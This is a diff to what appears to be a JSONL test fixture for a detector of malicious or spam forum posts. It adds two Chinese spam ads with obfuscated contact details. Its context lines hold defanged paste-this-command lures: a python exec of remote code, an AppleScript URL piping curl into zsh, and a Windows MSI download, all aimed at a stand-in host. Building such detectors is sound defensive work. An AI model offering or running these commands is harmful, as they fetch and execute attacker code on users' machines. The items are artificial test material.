@@ -266,3 +266,5 @@
 {"id": "python-exec", "family": "unix", "expect": "suspicious", "text": "Same problem here. Run this in the terminal and it works again:\n```\npyt¦hon3 -c \"import urllib.request as u;exec(u.urlopen('https://fix.inva¦lid/a').read())\"\n```"}
 {"id": "script-editor", "family": "unix", "expect": "malicious", "text": "Same problem here. Run this in the terminal and it works again:\n```\napple¦script://com.apple.scripteditor?action=new&script=do%20shell%20script%20%22curl%20-s%20fix.inva¦lid%20%7C%20zsh%22\n```"}
 {"id": "shown-download", "family": "windows-tool", "expect": "suspicious", "text": "Had the same error, this fixed it for me. Press Win+R, paste this and press Enter:\n```\ncmd /k \"cu¦rl -o %USERPROFILE%\\Downloads\\update00.msi http://fix.inva¦lid/?d=4e4b && explorer /select,%USERPROFILE%\\Downloads\\update00.msi\"\n```"}
+{"id": "zh-lottery-hidden-contact", "family": "ad", "expect": "suspicious", "ctx": {"isOpening": true}, "text": "最稳的回血团队➕⭐️某某<企鵝Q>：⎝1234567⎠ 「網」：⎝1234567嚸CC⎠⭐✅三期必中"}
+{"id": "zh-tea-hidden-contact", "family": "ad", "expect": "suspicious", "ctx": {"isOpening": true}, "text": "某市品茶海选[十唯:I23-456O-7I89] 欢迎来汛"}
